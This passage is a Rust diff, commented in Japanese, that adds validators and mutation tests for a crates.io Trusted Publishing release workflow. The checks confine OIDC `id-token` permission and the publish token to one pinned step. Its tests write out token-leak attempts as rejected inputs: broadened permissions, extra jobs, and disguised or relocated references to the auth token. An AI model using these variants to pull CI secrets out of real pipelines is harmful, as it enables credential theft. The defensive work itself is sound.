@@ -979,7 +979,455 @@ fn check_no_yaml_anchor(contents: &str) -> Result<(), String> {
     Ok(())
 }
 
-fn check_all(contents: &str) -> Result<(), String> {
+/// 空白・引用符（`'` `"`）・`\` を除き小文字化する（綴りの崩しで検査を迂回させない正規化）。
+fn norm(s: &str) -> String {
+    s.chars()
+        .filter(|c| !c.is_whitespace() && !matches!(*c, '\'' | '"' | '\\'))
+        .flat_map(char::to_lowercase)
+        .collect()
+}
+
+/// `permissions:` の入れ子（`indent` 桁より深い非空行）を `lines` から取り出す。
+fn permissions_block(lines: &[&str], heading: &str, indent: usize) -> Result<Vec<String>, String> {
+    let mut at = lines.iter().enumerate().filter(|(_, l)| **l == heading);
+    let (i, _) = at.next().ok_or(format!("`{heading}` が無い"))?;
+    if at.next().is_some() {
+        return Err(format!("`{heading}` が複数ある"));
+    }
+    Ok(lines[i + 1..]
+        .iter()
+        .take_while(|l| l.trim().is_empty() || l.len() - l.trim_start().len() > indent)
+        .filter(|l| !l.trim().is_empty())
+        .map(|l| l.to_string())
+        .collect())
+}
+
+/// OIDC 権限（`id-token`）の範囲を固定する（イシュー #3944）。`id-token: write` はジョブの全ステップへ
+/// 効くため、publish ジョブの `permissions` 以外（ワークフロー直下・verify・追加ジョブ・
+/// `write-all` 等の一括指定）にあれば拒否する。publish の `permissions` は 2 行と完全一致。
+fn check_permissions_scope(contents: &str) -> Result<(), String> {
+    let body = strip_comments(contents);
+    let lines: Vec<&str> = body.lines().collect();
+    let top = permissions_block(&lines, "permissions:", 0)
+        .map_err(|e| format!("ワークフロー直下の `permissions` が不正: {e}"))?;
+    if top != ["  contents: read"] {
+        return Err(format!(
+            "ワークフロー直下の `permissions` が `contents: read` だけでない: {top:?}"
+        ));
+    }
+    let (verify, publish) = jobs(contents)?;
+    let nv = norm(&verify);
+    if nv.contains("permissions") || nv.contains("id-token") {
+        return Err("`verify` に `permissions` / `id-token` がある（依存のビルドコードが動くため OIDC 権限を持たせない）".into());
+    }
+    let all = norm(&body);
+    let n = all.matches("id-token").count();
+    if n != 1 || all.contains("id_token") {
+        return Err(format!(
+            "`id-token` が publish ジョブの `permissions` 以外にある（出現 {n} 回）"
+        ));
+    }
+    for bulk in ["write-all", "read-all"] {
+        if all.contains(bulk) {
+            return Err(format!("`permissions` の一括指定 `{bulk}` がある"));
+        }
+    }
+    let count = all.matches("permissions").count();
+    if count != 2 {
+        return Err(format!(
+            "`permissions` がワークフロー直下と publish の 2 箇所だけでない（{count} 回）"
+        ));
+    }
+    let pub_lines: Vec<&str> = publish.lines().collect();
+    let block = permissions_block(&pub_lines, "    permissions:", 4)
+        .map_err(|e| format!("publish の `permissions` が不正: {e}"))?;
+    if block != ["      contents: read", "      id-token: write"] {
+        return Err(format!(
+            "publish の `permissions` が `contents: read` と `id-token: write` の 2 行と一致しない: {block:?}"
+        ));
+    }
+    Ok(())
+}
+
+/// 認証 action の固定: フル SHA 固定・ファイル全体でちょうど 1 回（publish ジョブ内）・
+/// 承認 SHA の検証（先頭ステップ）より後・`id: auth`。
+fn check_auth_action(contents: &str) -> Result<(), String> {
+    let body = strip_comments(contents);
+    let n = norm(&body).matches("crates-io-auth-action").count();
+    if n != 1 {
+        return Err(format!(
+            "認証 action がワークフロー全体でちょうど 1 回でない（{n} 回）"
+        ));
+    }
+    let (_, publish) = jobs(contents)?;
+    let steps = split_steps(&publish)?;
+    let hits: Vec<usize> = (0..steps.len())
+        .filter(|&i| {
+            step_keys(&steps[i])
+                .iter()
+                .any(|(k, v)| k == "uses" && v.starts_with(AUTH_ACTION))
+        })
+        .collect();
+    let [idx] = hits[..] else {
+        return Err("認証 action が publish ジョブにちょうど 1 回でない".into());
+    };
+    let keys = step_keys(&steps[idx]);
+    let uses = keys
+        .iter()
+        .find(|(k, _)| k == "uses")
+        .map(|(_, v)| v.as_str())
+        .unwrap_or_default();
+    if !is_sha_pinned_uses(uses) {
+        return Err(format!("認証 action が 40 桁 SHA 固定でない: {uses}"));
+    }
+    if idx == 0 {
+        return Err("認証 action が承認 SHA の検証より後にない".into());
+    }
+    let guard_idx = steps
+        .iter()
+        .position(|s| {
+            step_keys(s)
+                .iter()
+                .any(|(k, v)| k == "name" && *v == format!("\"{GUARD_STEP_NAME}\""))
+        })
+        .ok_or("publish に承認 SHA の検証ステップが無い")?;
+    if idx <= guard_idx {
+        return Err("認証 action が承認 SHA の検証より後にない".into());
+    }
+    let ids = steps
+        .iter()
+        .flat_map(|s| step_keys(s))
+        .filter(|(k, v)| k == "id" && v == "auth")
+        .count();
+    if ids != 1 || !keys.iter().any(|(k, v)| k == "id" && v == "auth") {
+        return Err("認証ステップの `id: auth` がちょうど 1 つ（認証ステップ自身）でない".into());
+    }
+    Ok(())
+}
+
+/// `${{ ... }}` の中身を列挙する（閉じが無ければ残り全部）。
+fn expressions(text: &str) -> Vec<String> {
+    let mut out = Vec::new();
+    let mut rest = text;
+    while let Some(i) = rest.find("${{") {
+        let after = &rest[i + 3..];
+        match after.find("}}") {
+            Some(j) => {
+                out.push(after[..j].to_string());
+                rest = &after[j + 2..];
+            }
+            None => {
+                out.push(after.to_string());
+                break;
+            }
+        }
+    }
+    out
+}
+
+/// 認証出力（`steps` コンテキスト）の参照を、publish の `cargo publish` ステップの env にある
+/// `CARGO_REGISTRY_TOKEN: ${{ steps.auth.outputs.token }}` の 1 行だけに限る。表記を列挙せず、
+/// 式（`${{ }}`・生の本文のコメントや `run:` 内を含む）と `if:` の値に `steps` を含むものを
+/// 全て数え、所定の式ちょうど 1 件でなければ拒否する（`steps['auth']`・`STEPS.auth`・
+/// `toJSON(steps)`・`steps.*` 等の間接参照も `steps` を含むため拒否側に倒れる）。
+fn check_auth_output_reference(contents: &str) -> Result<(), String> {
+    const ALLOWED_EXPR: &str = " steps.auth.outputs.token ";
+    const ALLOWED_VALUE: &str = "${{ steps.auth.outputs.token }}";
+    let mut refs: Vec<String> = expressions(contents)
+        .into_iter()
+        .filter(|e| e.to_lowercase().contains("steps"))
+        .collect();
+    for l in strip_comments(contents).lines() {
+        let t = l.trim_start().trim_start_matches("- ");
+        if let Some((k, v)) = split_kv(t) {
+            let block = matches!(v.chars().next(), Some('|' | '>'));
+            if k == "if" && (v.to_lowercase().contains("steps") || block) {
+                refs.push(v);
+            }
+        }
+    }
+    if refs.len() != 1 || refs[0] != ALLOWED_EXPR {
+        return Err(format!(
+            "認証出力の参照が所定の 1 箇所（`{ALLOWED_VALUE}`）だけでない: {refs:?}"
+        ));
+    }
+    let body = strip_comments(contents);
+    if norm(&body).matches("cargo_registry_token").count() != 1 {
+        return Err("`CARGO_REGISTRY_TOKEN` の綴りがちょうど 1 回でない".into());
+    }
+    let (_, publish) = jobs(contents)?;
+    let steps = split_steps(&publish)?;
+    let holders: Vec<usize> = (0..steps.len())
+        .filter(|&i| nested_value(&steps[i], "env", "CARGO_REGISTRY_TOKEN").is_some())
+        .collect();
+    let [h] = holders[..] else {
+        return Err(
+            "publish に `CARGO_REGISTRY_TOKEN` を env に持つステップがちょうど 1 つでない".into(),
+        );
+    };
+    if nested_value(&steps[h], "env", "CARGO_REGISTRY_TOKEN").as_deref() != Some(ALLOWED_VALUE) {
+        return Err(format!(
+            "`cargo publish` ステップの env の `CARGO_REGISTRY_TOKEN` が `{ALLOWED_VALUE}` でない"
+        ));
+    }
+    let auth = steps
+        .iter()
+        .position(|s| step_keys(s).iter().any(|(k, v)| k == "id" && v == "auth"))
+        .ok_or("認証ステップ（`id: auth`）が無い")?;
+    if auth >= h {
+        return Err("認証ステップが `cargo publish` ステップより後ろにある".into());
+    }
+    Ok(())
+}
+
+/// `cargo publish` の実行を 1 行に固定する。トークンを持つステップの `run:` は
+/// `set -euo pipefail` と下記の 1 行だけで、publish ジョブ内の `cargo publish` の綴りもこの 1 回だけ。
+fn check_publish_command(contents: &str) -> Result<(), String> {
+    const CMD: &str = "cargo publish -p \"${RELEASE_CRATE}\" --locked --no-verify";
+    let (_, publish) = jobs(contents)?;
+    // ステップ名（`name:` の値）は除き、実行側の綴りだけを数える。
+    let n = publish
+        .lines()
+        .filter(|l| !l.trim_start().trim_start_matches("- ").starts_with("name:"))
+        .filter(|l| l.contains("cargo publish"))
+        .count();
+    if n != 1 {
+        return Err(format!(
+            "publish ジョブの `cargo publish` が 1 回でない（{n} 回）"
+        ));
+    }
+    let steps = split_steps(&publish)?;
+    let step = steps
+        .iter()
+        .find(|s| nested_value(s, "env", "CARGO_REGISTRY_TOKEN").is_some())
+        .ok_or("トークンを持つ `cargo publish` ステップが無い")?;
+    let script = guard_script(step)?;
+    let lines: Vec<&str> = script.lines().filter(|l| !l.trim().is_empty()).collect();
+    if lines != ["set -euo pipefail", CMD] {
+        return Err(format!(
+            "`cargo publish` ステップの run が `{CMD}` を含む所定の 2 行と一致しない: {lines:?}"
+        ));
+    }
+    Ok(())
+}
+
+/// publish ジョブのステップ列の許可リスト（コメント除去後・ステップ名）。
+const PUBLISH_STEP_NAMES: [&str; 5] = [
+    "\"guard: 承認 SHA（expected_sha）の検証\"",
+    "Checkout",
+    "Setup Rust toolchain",
+    "\"auth: crates.io Trusted Publishing\"",
+    "\"publish: cargo publish\"",
+];
+
+/// checkout ステップ本体（コメント除去後）の固定内容。
+const PUBLISH_CHECKOUT_STEP: &str = "      - name: Checkout
+        uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        with:
+          ref: ${{ github.sha }}
+          submodules: false
+          persist-credentials: false
+";
+
+/// setup（rustup）ステップ本体の固定内容。
+const PUBLISH_SETUP_STEP: &str = "      - name: Setup Rust toolchain
+        run: |
+          set -euo pipefail
+          if ! command -v rustup >/dev/null 2>&1 || ! rustup --version >/dev/null 2>&1; then
+            echo \"::error::environment error: rustup is not available on this runner (not installed or broken). Network installation is intentionally not performed in the publish job.\"
+            exit 1
+          fi
+          rustup show
+";
+
+/// 認証ステップ本体の固定内容。キーは `name`・`id`・`uses` だけ（`with` / `env` / `if` 等を持たない）。
+const PUBLISH_AUTH_STEP: &str = "      - name: \"auth: crates.io Trusted Publishing\"
+        id: auth
+        uses: rust-lang/crates-io-auth-action@3268eb413133e2960fa4ae0e963ca76380c54cd9 # v1.0.6
+";
+
+/// `cargo publish` ステップ本体の固定内容。`env` は `CARGO_REGISTRY_TOKEN` と `CARGO_TARGET_DIR` だけ。
+const PUBLISH_CARGO_STEP: &str = "      - name: \"publish: cargo publish\"
+        env:
+          CARGO_REGISTRY_TOKEN: ${{ steps.auth.outputs.token }}
+          CARGO_TARGET_DIR: ${{ runner.temp }}/fandhe-frontend-release-target
+        run: |
+          set -euo pipefail
+          cargo publish -p \"${RELEASE_CRATE}\" --locked --no-verify
+";
+
+/// publish ジョブのヘッダ（`publish:` から `steps:` の直前まで、コメント除去後）の固定内容。
+/// ジョブの `env` はステップの `env` と合成され、`defaults` / `container` / `services` も
+/// 全ステップへ効くため、`env`（`CARGO_HTTP_PROXY`・`BASH_ENV` 等）を含め完全一致で固定する。
+const PUBLISH_JOB_HEADER: &str = "  publish:
+    name: \"publish: cargo publish (${{ inputs.crate }})（要 環境承認）\"
+    needs: verify
+    if: ${{ inputs.mode == 'publish' }}
+    runs-on: ubuntu-latest
+    timeout-minutes: 30
+    environment: crates-io-release
+    permissions:
+      contents: read
+      id-token: write
+    env:
+      RELEASE_CRATE: ${{ inputs.crate }}
+";
+
+/// publish ジョブ先頭の guard ステップ本体（コメント除去後）の固定内容。
+const PUBLISH_GUARD_STEP: &str = "      - name: \"guard: 承認 SHA（expected_sha）の検証\"
+        shell: bash
+        env:
+          RELEASE_MODE: ${{ inputs.mode }}
+          RELEASE_EXPECTED_SHA: ${{ inputs.expected_sha }}
+          RELEASE_RUN_SHA: ${{ github.sha }}
+        run: |
+          set -euo pipefail
+          if [ \"${RELEASE_MODE}\" = \"publish\" ] && [ -z \"${RELEASE_EXPECTED_SHA}\" ]; then
+            echo \"::error::expected_sha is required when mode is publish.\"
+            exit 1
+          fi
+          if [ -n \"${RELEASE_EXPECTED_SHA}\" ]; then
+            if [[ ! \"${RELEASE_EXPECTED_SHA}\" =~ ^[0-9a-f]{40}$ ]]; then
+              echo \"::error::expected_sha must be a 40-character lowercase hexadecimal commit SHA.\"
+              exit 1
+            fi
+            if [ \"${RELEASE_EXPECTED_SHA}\" != \"${RELEASE_RUN_SHA}\" ]; then
+              echo \"::error::expected_sha does not match the commit this workflow run resolved (github.sha). The branch may have advanced after the SHA was approved.\"
+              exit 1
+            fi
+          fi
+";
+
+/// ワークフロー直下のキー（インデント 0 の行）の許可リスト。直下の `env:` / `defaults:` は
+/// 全ジョブの全ステップへ効くため、現れたら拒否される（キーの並びごと固定）。
+const TOP_LEVEL_LINES: [&str; 5] = [
+    "name: release",
+    "on:",
+    "permissions:",
+    "concurrency:",
+    "jobs:",
+];
+
+/// ワークフロー直下のキーを許可リストと完全一致させる（`env` / `defaults` の混入を拒否）。
+fn check_top_level_keys(contents: &str) -> Result<(), String> {
+    let body = strip_comments(contents);
+    let lines: Vec<&str> = body
+        .lines()
+        .filter(|l| !l.trim().is_empty() && !l.starts_with([' ', '\t']))
+        .map(str::trim_end)
+        .collect();
+    if lines != TOP_LEVEL_LINES {
+        return Err(format!(
+            "ワークフロー直下のキーが許可リストと一致しない（`env` / `defaults` 等は不可）: {lines:?}"
+        ));
+    }
+    Ok(())
+}
+
+/// publish ジョブのヘッダ（`steps:` より前）が固定内容と完全一致すること。
+fn check_publish_header(contents: &str) -> Result<(), String> {
+    let (_, publish) = jobs(contents)?;
+    let at = publish
+        .find("\n    steps:")
+        .ok_or("publish に steps が無い")?;
+    let header: String = publish[1..at + 1]
+        .lines()
+        .filter(|l| !l.trim().is_empty())
+        .map(|l| format!("{l}\n"))
+        .collect();
+    if header != PUBLISH_JOB_HEADER {
+        return Err(format!(
+            "publish ジョブのヘッダ（`steps:` より前）が固定内容と一致しない: {header:?}"
+        ));
+    }
+    Ok(())
+}
+
+/// publish ジョブのステップ列を許可リストと完全一致させる（`id-token: write` を持つジョブで
+/// 任意コード・`build.rs` / proc-macro を走らせない前提と、プロキシ・別レジストリ・認証 action の
+/// `with` / `env` による短期トークンの流出を防ぐ。`--no-verify` の前提）。
+fn check_publish_steps(contents: &str) -> Result<(), String> {
+    let (_, publish) = jobs(contents)?;
+    let steps = split_steps(&publish)?;
+    let names: Vec<String> = steps
+        .iter()
+        .map(|s| {
+            step_keys(s)
+                .into_iter()
+                .find(|(k, _)| k == "name")
+                .map(|(_, v)| v)
+                .unwrap_or_default()
+        })
+        .collect();
+    if names != PUBLISH_STEP_NAMES {
+        return Err(format!(
+            "publish のステップ名の並びが許可リストと一致しない: {names:?}"
+        ));
+    }
+    for (i, want) in [
+        (0, PUBLISH_GUARD_STEP),
+        (1, PUBLISH_CHECKOUT_STEP),
+        (2, PUBLISH_SETUP_STEP),
+        (3, PUBLISH_AUTH_STEP),
+        (4, PUBLISH_CARGO_STEP),
+    ] {
+        if steps[i] != want {
+            return Err(format!(
+                "publish のステップ `{}` の本文が固定内容と一致しない",
+                names[i]
+            ));
+        }
+    }
+    Ok(())
+}
+
+/// Trusted Publishing 固有の契約（イシュー #3944）。`check_all` から呼ぶ。
+fn check_trusted_publishing(contents: &str) -> Result<(), String> {
+    check_permissions_scope(contents)?;
+    check_auth_action(contents)?;
+    check_auth_output_reference(contents)?;
+    check_publish_command(contents)
+}
+
+/// `jobs:` 直下（インデント 2 のキー）のジョブ名が `verify` → `publish` の 2 つだけであること。
+/// `environment: crates-io-release` を持つ追加ジョブ等の混入を拒否する。
+fn check_job_names(contents: &str) -> Result<(), String> {
+    let body = strip_comments(contents);
+    let mut names: Vec<String> = Vec::new();
+    let mut in_jobs = false;
+    for l in body.lines() {
+        if l.starts_with("jobs:") {
+            in_jobs = true;
+            continue;
+        }
+        if !in_jobs || l.trim().is_empty() {
+            continue;
+        }
+        if !l.starts_with(' ') {
+            break;
+        }
+        if l.starts_with("  ") && !l.starts_with("   ") {
+            names.push(l.trim().to_string());
+        }
+    }
+    if names != ["verify:", "publish:"] {
+        return Err(format!(
+            "`jobs:` 直下のジョブが `verify` → `publish` の 2 つだけでない: {names:?}"
+        ));
+    }
+    Ok(())
+}
+
+/// ステップ本体・ジョブヘッダ・ワークフロー直下のキーの全文固定（イシュー #3944）。
+fn check_pinned_text(contents: &str) -> Result<(), String> {
+    check_publish_steps(contents)?;
+    check_publish_header(contents)?;
+    check_top_level_keys(contents)?;
+    check_job_names(contents)
+}
+
+/// 全文固定（`check_pinned_text`）を除く検査。範囲判定・ガード検知など個別の論理を試すテストが使う。
+fn check_all_without_pinned_text(contents: &str) -> Result<(), String> {
     check_input(contents)?;
     check_token_only_in_steps(contents)?;
     let (verify, publish) = jobs(contents)?;
@@ -995,7 +1443,13 @@ fn check_all(contents: &str) -> Result<(), String> {
     check_publish_pinned_uses(contents)?;
     check_token_secret_only_in_publish(contents)?;
     check_no_secrets_reference(contents)?;
+    check_trusted_publishing(contents)?;
     check_no_yaml_anchor(contents)
+}
+
+fn check_all(contents: &str) -> Result<(), String> {
+    check_all_without_pinned_text(contents)?;
+    check_pinned_text(contents)
 }
 
 #[test]
@@ -1156,7 +1610,7 @@ fn guard_script_body_mentioning_keys_is_not_a_false_positive() {
     );
     let mutated = src.replace(anchor, &to);
     assert_ne!(src, mutated);
-    if let Err(msg) = check_all(&mutated) {
+    if let Err(msg) = check_all_without_pinned_text(&mutated) {
         panic!("run 本文中のキー文字列を誤検出した: {msg}");
     }
 }
@@ -1325,7 +1779,7 @@ fn guard_script_body_with_quoted_keys_is_not_a_false_positive() {
         1,
     );
     let mutated = src.replace(anchor, &to);
-    if let Err(msg) = check_all(&mutated) {
+    if let Err(msg) = check_all_without_pinned_text(&mutated) {
         panic!("run 本文中の引用符付きキー文字列を誤検出した: {msg}");
     }
 }
@@ -1643,10 +2097,14 @@ fn mutation_publish_second_or_unpinned_uses_is_rejected() {
     let sha = "3d3c42e5aac5ba805825da76410c181273ba90b1";
     // 固定済みの 2 個目は許容、可変・不正表記は拒否（いずれも publish 側のみへ挿入）。
     let ok = format!("      - uses: actions/cache@{sha}\n");
+    // 固定済みの追加 uses は SHA 固定の検査単体では許容される。ただし #3944 のステップ列の
+    // 許可リスト（`check_publish_steps`）が、追加ステップそのものを拒否する。
+    let m = replace_last(&src, anchor, &format!("{ok}{anchor}"));
     assert!(
-        check_all(&replace_last(&src, anchor, &format!("{ok}{anchor}"))).is_ok(),
-        "SHA 固定の追加 uses は許容される"
+        check_publish_pinned_uses(&m).is_ok(),
+        "SHA 固定の追加 uses は固定検査では許容される"
     );
+    assert!(check_all(&m).is_err(), "ステップ列の許可リストが拒否する");
     for bad in [
         "      - uses: actions/checkout@v7\n".to_string(),
         "      - uses: Fandhe-AI/actions/rust-toolchain-setup@latest\n".to_string(),
@@ -2203,7 +2661,7 @@ fn later_job_is_excluded_from_publish_range() {
     {
         let m = insert_at_job_end(&src, "publish", &frag);
         assert_ne!(m, src, "{label}");
-        if let Err(e) = check_all(&m) {
+        if let Err(e) = check_all_without_pinned_text(&m) {
             panic!("{label}: {e}");
         }
         // 後続ジョブは publish の範囲に入らず、publish 本文は実ファイルと同じ。
@@ -2348,7 +2806,7 @@ fn comment_lines_in_publish_are_rejected_but_comments_between_jobs_are_outside()
             ),
             ("本文末", insert_at_job_end(&src, "publish", comment)),
         ] {
-            if let Err(e) = check_all(&m) {
+            if let Err(e) = check_all_without_pinned_text(&m) {
                 panic!("{label} {comment:?}: {e}");
             }
             // publish の範囲は実ファイルと同じで、末尾のコメントを含まない。
@@ -2448,7 +2906,7 @@ fn middle_job_is_excluded_from_verify_range() {
     {
         let m = insert_at_job_end(&src, "verify", &frag);
         assert_ne!(m, src, "{label}");
-        if let Err(e) = check_all(&m) {
+        if let Err(e) = check_all_without_pinned_text(&m) {
             panic!("{label}: {e}");
         }
         // 間のジョブは verify にも publish にも入らず、本文は実ファイルと同じ。
@@ -2617,7 +3075,7 @@ fn trailing_top_level_blocks_are_outside_the_job_range() {
     let with_comment = moved.replacen("\npermissions:\n", "\n# end\n  # blocks\npermissions:\n", 1);
     assert_ne!(with_comment, moved);
     for m in [&moved, &with_comment] {
-        if let Err(e) = check_all(m) {
+        if let Err(e) = check_all_without_pinned_text(m) {
             panic!("{e}");
         }
         let (verify, publish) = jobs(m).expect("範囲");
@@ -2720,7 +3178,7 @@ fn same_name_keys_outside_jobs_are_not_job_headings() {
         let after = format!("{}\n\n{block}", src.trim_end());
         for (pos, m) in [("jobs: の前", before), ("jobs: の後", after)] {
             assert_ne!(m, src, "{label} {pos}");
-            if let Err(e) = check_all(&m) {
+            if let Err(e) = check_all_without_pinned_text(&m) {
                 panic!("{label} {pos}: {e}");
             }
             let (verify, publish) = jobs(&m).expect("範囲");
@@ -2734,7 +3192,7 @@ fn same_name_keys_outside_jobs_are_not_job_headings() {
 fn jobs_key_must_appear_exactly_once_and_exactly() {
     let src = read_release_workflow();
     let moved = move_permissions_to_end(&src);
-    assert!(check_all(&moved).is_ok());
+    assert!(check_all_without_pinned_text(&moved).is_ok());
     for (label, m) in [
         // 別ブロックの同名キーを起点にさせない（`jobs:` が無ければ見出しは存在しない）。
         ("欠落", src.replacen("\njobs:\n", "\nnojobs:\n", 1)),
@@ -2830,4 +3288,595 @@ fn trusted_publishing_token_steps_are_guarded_and_secrets_are_forbidden() {
         src.trim_end()
     );
     assert!(check_all(&m).is_err(), "後続ステップが出力を参照");
+}
+
+// ---- イシュー #3944: Trusted Publishing の権限・トークン範囲の変異テスト ----
+
+/// 検査関数 `f` が変異後の本文を拒否し、エラー文に `reason` を含むこと。`check_all` も拒否すること。
+fn assert_rejected_with(f: fn(&str) -> Result<(), String>, m: &str, reason: &str, label: &str) {
+    let e = f(m).expect_err(label);
+    assert!(e.contains(reason), "{label}: 理由が違う: {e}");
+    assert!(check_all(m).is_err(), "{label}: check_all が通った");
+}
+
+const PUBLISH_PERMS: &str = "    permissions:\n      contents: read\n      id-token: write\n";
+const TOKEN_ENV: &str = "          CARGO_REGISTRY_TOKEN: ${{ steps.auth.outputs.token }}\n";
+const PUBLISH_CMD_LINE: &str =
+    "          cargo publish -p \"${RELEASE_CRATE}\" --locked --no-verify\n";
+const AUTH_USES: &str =
+    "uses: rust-lang/crates-io-auth-action@3268eb413133e2960fa4ae0e963ca76380c54cd9 # v1.0.6";
+
+#[test]
+fn trusted_publishing_contract_holds_for_real_file() {
+    let src = read_release_workflow();
+    for (name, r) in [
+        ("permissions", check_permissions_scope(&src)),
+        ("auth_action", check_auth_action(&src)),
+        ("auth_output", check_auth_output_reference(&src)),
+        ("publish_command", check_publish_command(&src)),
+    ] {
+        assert!(r.is_ok(), "{name}: {r:?}");
+    }
+    assert!(
+        src.contains(PUBLISH_PERMS) && src.contains(TOKEN_ENV) && src.contains(PUBLISH_CMD_LINE)
+    );
+}
+
+#[test]
+fn mutation_workflow_level_permissions_are_rejected_with_reason() {
+    let src = read_release_workflow();
+    let top = "permissions:\n  contents: read\n";
+    assert!(src.contains(top));
+    for to in [
+        "permissions:\n  contents: read\n  id-token: write\n",
+        "permissions:\n  contents: write\n",
+        "permissions: write-all\n",
+        "permissions: read-all\n",
+        "permissions:\n  contents: read\n  actions: read\n",
+    ] {
+        let m = src.replacen(top, to, 1);
+        assert_rejected_with(
+            check_permissions_scope,
+            &m,
+            "ワークフロー直下の `permissions`",
+            to,
+        );
+    }
+    let m = src.replacen(top, "", 1);
+    assert_rejected_with(
+        check_permissions_scope,
+        &m,
+        "ワークフロー直下の `permissions`",
+        "欠落",
+    );
+}
+
+#[test]
+fn mutation_id_token_outside_publish_permissions_is_rejected_with_reason() {
+    let src = read_release_workflow();
+    // verify ジョブへ permissions（write-all・id-token）を足す。
+    for frag in [
+        "    permissions:\n      id-token: write\n",
+        "    permissions: write-all\n",
+        "    permissions:\n      contents: read\n",
+    ] {
+        let m = src.replacen("  verify:\n", &format!("  verify:\n{frag}"), 1);
+        assert_ne!(m, src);
+        assert_rejected_with(
+            check_permissions_scope,
+            &m,
+            "`verify` に `permissions`",
+            frag,
+        );
+    }
+    // 追加のジョブへ id-token を足す。
+    let m = insert_at_job_end(
+        &src,
+        "publish",
+        "  extra:\n    runs-on: ubuntu-latest\n    permissions:\n      id-token: write\n    steps:\n      - run: echo\n",
+    );
+    assert_rejected_with(
+        check_permissions_scope,
+        &m,
+        "`id-token` が publish ジョブの `permissions` 以外",
+        "追加ジョブ",
+    );
+    // publish 内の別の位置（env）へ綴りを置く。
+    let m = src.replacen(TOKEN_ENV, &format!("{TOKEN_ENV}          X: id-token\n"), 1);
+    assert_rejected_with(
+        check_permissions_scope,
+        &m,
+        "`id-token` が publish ジョブの `permissions` 以外",
+        "env",
+    );
+    // 一括指定。
+    let m = src.replacen(PUBLISH_PERMS, "    permissions: write-all\n", 1);
+    assert_rejected_with(
+        check_permissions_scope,
+        &m,
+        "`id-token`",
+        "publish write-all",
+    );
+    let m = src.replacen("  verify:\n", "  verify:\n    permissions: write-all\n", 1);
+    assert_rejected_with(
+        check_permissions_scope,
+        &m,
+        "`verify` に `permissions`",
+        "verify write-all",
+    );
+}
+
+#[test]
+fn mutation_publish_permissions_not_exactly_two_lines_is_rejected_with_reason() {
+    let src = read_release_workflow();
+    let reason =
+        "publish の `permissions` が `contents: read` と `id-token: write` の 2 行と一致しない";
+    for to in [
+        "    permissions:\n      contents: read\n      id-token: write\n      actions: write\n",
+        "    permissions:\n      contents: write\n      id-token: write\n",
+        "    permissions:\n      id-token: write\n",
+        "    permissions:\n      id-token: write\n      contents: read\n",
+        "    permissions:\n      contents: read\n      id-token: write\n      packages: read\n",
+    ] {
+        let m = src.replacen(PUBLISH_PERMS, to, 1);
+        assert_rejected_with(check_permissions_scope, &m, reason, to);
+    }
+    let m = src.replacen(
+        PUBLISH_PERMS,
+        "    permissions: { contents: read, id-token: write }\n",
+        1,
+    );
+    assert_rejected_with(
+        check_permissions_scope,
+        &m,
+        "publish の `permissions` が不正",
+        "フロー記法",
+    );
+}
+
+#[test]
+fn mutation_auth_action_pin_count_and_order_are_rejected_with_reason() {
+    let src = read_release_workflow();
+    assert!(src.contains(AUTH_USES));
+    // 可変参照・短縮 SHA・大文字 SHA。
+    for to in [
+        "uses: rust-lang/crates-io-auth-action@v1 # v1",
+        "uses: rust-lang/crates-io-auth-action@main",
+        "uses: rust-lang/crates-io-auth-action@3268eb4 # v1.0.6",
+        "uses: rust-lang/crates-io-auth-action@3268EB413133E2960FA4AE0E963CA76380C54CD9",
+    ] {
+        let m = src.replacen(AUTH_USES, to, 1);
+        assert_rejected_with(check_auth_action, &m, "40 桁 SHA 固定でない", to);
+    }
+    // 2 回目の認証（publish 内の複製・verify への追加）と削除。
+    let dup = format!("      - {AUTH_USES}\n");
+    let m = src.replacen(
+        AUTH_STEP_NAME_LINE,
+        &format!("{dup}{AUTH_STEP_NAME_LINE}"),
+        1,
+    );
+    assert_rejected_with(
+        check_auth_action,
+        &m,
+        "ちょうど 1 回でない",
+        "publish 内の複製",
+    );
+    let first = "      - name: \"guard: 承認 SHA（expected_sha）の検証\"\n";
+    let m = src.replacen(first, &format!("{dup}{first}"), 1);
+    assert_rejected_with(
+        check_auth_action,
+        &m,
+        "ちょうど 1 回でない",
+        "verify への追加",
+    );
+    let m = src.replacen(AUTH_USES, "run: echo", 1);
+    assert_rejected_with(check_auth_action, &m, "ちょうど 1 回でない", "削除");
+    // 承認 SHA の検証より前へ移す（publish の先頭）。認証ステップ本体を元の位置から消して先頭へ置く。
+    let step = format!("{AUTH_STEP_NAME_LINE}        id: auth\n        {AUTH_USES}\n");
+    let comments_free = src
+        .lines()
+        .filter(|l| {
+            !l.trim_start().starts_with("# OIDC で")
+                && !l.trim_start().starts_with("# 承認 SHA の検証より後ろ")
+        })
+        .collect::<Vec<_>>()
+        .join("\n")
+        + "\n";
+    assert!(
+        comments_free.contains(&step),
+        "認証ステップの形が想定と違う"
+    );
+    let removed = comments_free.replacen(&step, "", 1);
+    let m = replace_last(&removed, first, &format!("{step}\n{first}"));
+    assert_rejected_with(
+        check_auth_action,
+        &m,
+        "承認 SHA の検証より後にない",
+        "検証より前",
+    );
+    // `id: auth` の改名。
+    let m = src.replacen("        id: auth\n", "        id: other\n", 1);
+    assert_rejected_with(check_auth_action, &m, "`id: auth`", "id 改名");
+}
+
+#[test]
+fn mutation_auth_output_reference_variants_are_rejected_with_reason() {
+    let src = read_release_workflow();
+    let reason = "認証出力の参照が所定の 1 箇所";
+    let value = "${{ steps.auth.outputs.token }}";
+    // 所定の 1 行そのものの表記違い（ドット・ブラケット・引用符・空白・大文字・間接参照）。
+    for expr in [
+        "steps['auth'].outputs.token",
+        "steps[\"auth\"].outputs.token",
+        "steps.auth['outputs'].token",
+        "steps.auth.outputs['token']",
+        "steps['auth']['outputs']['token']",
+        "steps . auth . outputs . token",
+        "STEPS.AUTH.OUTPUTS.TOKEN",
+        "steps.auth.outputs.*",
+        "toJSON(steps)",
+        "toJSON(steps.auth)",
+        "steps[format('{0}', 'auth')].outputs.token",
+        "steps.auth.outputs.token || ''",
+        "steps.auth.outputs.token\n          ",
+    ] {
+        let m = src.replacen(value, &format!("${{{{ {expr} }}}}"), 1);
+        assert_ne!(m, src);
+        assert_rejected_with(check_auth_output_reference, &m, reason, expr);
+    }
+    // 所定の位置以外への追加（表記違いも含む）。guard の env・後続ステップの env/with/run・if・コメント内の式。
+    let guard = "      - name: \"guard: 承認 SHA（expected_sha）の検証\"\n";
+    let extras = [
+        "steps.auth.outputs.token",
+        "steps['auth'].outputs['token']",
+        "steps[\"auth\"].outputs.token",
+        "steps.auth['outputs'].token",
+        "toJSON(steps)",
+    ];
